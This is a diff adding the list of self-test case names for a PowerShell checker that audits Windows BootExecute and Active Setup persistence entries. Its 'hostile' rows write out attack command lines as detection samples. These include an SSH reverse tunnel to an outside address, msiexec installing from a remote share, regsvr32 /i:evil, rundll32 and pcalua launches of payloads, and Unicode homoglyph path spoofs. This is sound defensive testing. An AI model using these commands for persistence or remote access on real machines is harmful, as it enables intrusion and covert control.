@@ -1,0 +1,98 @@
+# Cases of tools\boot_activesetup_check.ps1 -SelfTest that must keep existing,
+# by their exact names (one per line; lines that begin with # are notes).
+# lint.yml greps the self-test's output for "[OK]   <name>" for each of them,
+# so a hostile case cannot be deleted or renamed quietly while the floor on
+# the number of cases still holds. When a case is renamed on purpose, rename
+# it here in the same change.
+the stock entry with an autochk.exe that is not validly signed is CRITICAL, never [OK]
+a signer whose name only BEGINS with Microsoft (the hardware-compatibility publisher signs other vendors' code) is not Microsoft
+another Microsoft native tool copied over autochk.exe is a WARNING under the stock entry, never [OK]
+hostile boot: Microsoft's own autofmt told to format a volume is a WARNING, never INFO and never the all-clear
+and the line never tells the reader to restart: a restart is when the entry runs
+Windows servicing's own entry, by its exact form in SetupExecute, is a WARNING that explains the pending update
+poqexec in another form or another value gets no servicing explanation: BootExecute 'C:\Windows\System32\poqexec.exe /display_progress \SystemRoot\WinSxS\pending.xml'
+a Microsoft-signed file reached by climbing out of System32 is a WARNING on the file it really is, and is not called an antivirus scanner
+a BootExecute stored as bytes is ONE WARNING that it is not text, never a line per byte
+a program in Execute is graded: Session Manager reads that value too
+a program in S0InitialCommand is graded: Session Manager reads that value too
+a sibling value that could not be read is a gap, and the all-clear is not said over it
+and it is raised, with no all-clear: 'autocheck autoch<U+212A> *'
+not the stock entry: 'autocheck autochk<U+00A0>/k'
+Active Setup '"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iesetup.dll",IEHardenUser' reads [OK] on iesetup.dll (Windows folder spelled C:\WINDOWS)
+Active Setup '"C:\Program Files\Google\Chrome\Application\158.0.8127.89\Installer\chrmstp.exe" --configure-user-settings --verbose-logging --system-level' reads [OK] on chrmstp.exe (Windows folder spelled C:\Windows)
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: 'C:\Windows\System32\ie4uinit.exe -BaseSettings'
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: 'C:\Windows\SysWOW64\ie4uinit.exe -UserConfig'
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: 'C:\Windows\System32\ie4uinit -UserConfig'
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: 'rundll32 iesetup.dll,IEHardenUser'
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: 'C:\Program Files\Windows Mail\WinMail.exe OCInstallUserConfigOE'
+a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: '"C:\Program Files (x86)\Microsoft\Edge\Application\8.8.8.8\Installer\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge'
+another vendor's signed program with plain switches is INFO naming its signer, not raised and not [OK]: '"C:\Program Files\Vendor\app.exe" /cmd /install'
+another vendor's signed program with plain switches is INFO naming its signer, not raised and not [OK]: '"C:\Program Files\Vendor\app.exe" --enc utf8'
+a stated limit, pinned so it cannot change unnoticed: a word directly after a bare switch reads as its value, so a signed tool given "-N relay" is listed, not raised
+msiexec by product code is INFO that says the package is not traced, never [OK]: 'msiexec.exe /fu {11111111-2222-3333-4444-555555555555} /qn /l*v %TEMP%\repair.log'
+a program that is gone from an administrator-only folder is INFO (stale), never OK and never raised: 'C:\PROGRA~1\Old\gone.exe /x'
+a known line whose DLL is signed under a name that only BEGINS with Microsoft is not Windows' own file: listed with that signer, never [OK]
+a switched-off entry that WOULD be raised is a WARNING that says both things
+a 31,000-character StubPath is a WARNING, not parsed: no file is probed and no name looked up
+a StubPath that GROWS past the limit once its %variables% are filled in is a WARNING, not parsed and not probed
+a StubPath with a line break inside is a WARNING, not parsed (no token may end before a line break)
+only the EXACT text is Windows' own: '/userinstall' is judged like any line (here stale: C:\userinstall.exe is absent and only an administrator can put it there)
+an unquoted path is run by its FIRST reading that exists: a planted C:\Program.exe is the program, and is raised
+an unquoted path with a FILE at an earlier reading (C:\Program, no extension) is a WARNING: which file runs depends on how Windows reads the line
+a name without a folder that is in BOTH the Windows folder and System32 is a WARNING naming both
+every row of the hostile tables is a pair: a line, and what its verdict must say
+the same 424 cases hold under a Turkish regional format, where I and i are different letters (424 ran)
+a file probe that throws is 'unread', never 'absent'
+no network, mapped, removable, device, stream or over-long path reached the file probe
+no name with a drive, a separator, a stream or a device name reached the search-path lookup
+the search-path lookup itself refuses a name that is not a plain file name, whoever calls it
+walk: a link on the way is not followed -- nothing below it is touched
+walk: a folder whose attributes could not be read is UNREAD, and nothing below it is touched (a failed read is not the end of the walk)
+walk: a folder name ending in a space UNDER A LINK is never listed -- the link is met first
+walk: ... for every letter, not only A-Z (the cautious answer is "it is there")
+exact comparisons: a soft hyphen, a zero-width space, KELVIN SIGN and dotted capital I are never equal to nothing, k or i
+only the whole name of a Microsoft signer counts; a name that begins with Microsoft does not
+the summary line says how many lines are known, how many are only listed and how many are switched off -- never "none suspicious" over lines that say "not cleared"
+a report that prints a character by its number explains the notation once; one that prints none does not
+a component key, name or StubPath holding a line break cannot write a report line of its own
+more components than any Windows holds: exactly 512 are graded and the rest -- graded or not even opened -- is a raised gap, never an all-clear
+every function of this tool is on exactly one list: pure (judges text, touches nothing) or a door (touches the registry or the disk)
+the pure functions use only the listed commands, types, methods and operators: no door to the disk but the injected probes, and no comparison by language rules (read from this file's own syntax tree)
+and the reading was not empty: it saw the commands, types, methods, operators, patterns and probe calls of those functions
+the doors are opened from named places only: the file reader from the cached probe, the probe from the live half, and the live half runs no command that is not on its list
+hostile: 'cmd.exe /D /C start C:\Windows\System32\wscript.exe C:\ProgramData\Acme\x.vbs' is raised
+hostile: 'C:\Windows\System32\cmd.exe /C start C:\Windows\System32\ie4uinit.exe -ClearIconCache' is raised
+hostile: 'pcalua.exe -a C:\ProgramData\Acme\evil.exe' is raised
+hostile: 'evil.payload /s' is raised
+hostile: 'updater /s' is raised
+hostile: 'rundll32.exe pcwutl.dll,LaunchApplication calc' is raised
+hostile: '"C:\Program Files\Acme\helper.exe" /c echo hi' is raised
+hostile: '"C:\Program Files\OpenSSH\ssh.exe" -N -R 2222:localhost:3389 user@203.0.113.7' is raised
+hostile: 'C:/Program Files/Acme.v2/evil /s' is raised
+hostile: 'C:\ProgramData\Vendor\signedtool.exe /x' is raised
+hostile: 'msiexec.exe /i //203.0.113.7/share/x.dat /qn' is raised
+hostile: '"C:\Program Files\LinkDir\tool.exe" /s' is raised
+hostile: '"C:\Program Files (x86)\Microsoft\Edge\Application\9.9.9.9\Installer\setup.exe" --configure-user-settings --ve...' is raised
+hostile: '"C:\Program Files\Google\Chrome\Application\1.0\Installer\chrmstp.exe" --configure-user-settings --verbose-log...' is raised
+hostile: 'C:\Windows\System32\rundll32.exe "C:\Program Files\Vendor\iedkcs32.dll",BrandIEActiveSetup SIGNUP' is raised
+hostile: '"C:\Windows\SysWOW64\rundll32.exe" "C:\Windows\SysWOW64\iedkcs32.dll",BrandIEActiveSetup SIGNUP' is raised
+hostile: 'C:\Windows\System32\rundll32.exe "C:\Program Files\Acme\lib",Run' is raised
+hostile: 'C:\Windows\System32\regsvr32.exe /s /n /u /i:evil "C:\Program Files\Vendor\signed.dll"' is raised
+hostile: 'msiexec.exe /i "C:\Program Files\Vendor\signed.msi" TRANSFORMS=evil /qn' is raised
+hostile: '"C:\Program Files\Vendor\app.exe" tunnel run office' is raised
+hostile: '"C:\Program Files\Vendor\app.exe" --mode=quiet relay' is raised
+hostile: '"C:\Program Files\Vendor\app.exe" /config C:\ProgramData\Vendor\cfg.xml' is raised
+hostile: '"C:\Program Files\Vendor\app.exe" --connect relay.example.net' is raised
+hostile: '"C:\Program Files\Acme\vcmd.exe" /x' is raised
+hostile: 'C:\Windows\<U+00AD>\System32\ie4uinit.exe -UserConfig' is raised
+hostile: 'C:\W<U+0130>ndows\System32\ie4uinit.exe -UserConfig' is raised
+hostile: 'C:\Windows\Trac<U+0131>ng\gone.exe' is raised
+hostile: 'C:\Program Files\Vendor\app<U+00A0>' is raised
+hostile: 'U<U+200B>' is raised
+hostile: 'C:\Windows\TRACING\gone.exe' is raised
+hostile: 'https://evil.example/landing' is raised
+hostile: 'C:\Users\.\Public\tool.exe /s' is CRITICAL
+hostile: 'C:\Users\victim\DOWNLO~1\tool.exe' is CRITICAL
+hostile: 'C:\USERS\PUBLIK\later.exe' is CRITICAL
+hostile: '"C:\Program Files\Vendor\app.exe" /load \Users\.\Public\evil.dat' is CRITICAL
+hostile: 'rundll32.exe url.dll,FileProtocolHandler C:\ProgramData\Acme\evil.exe' is CRITICAL
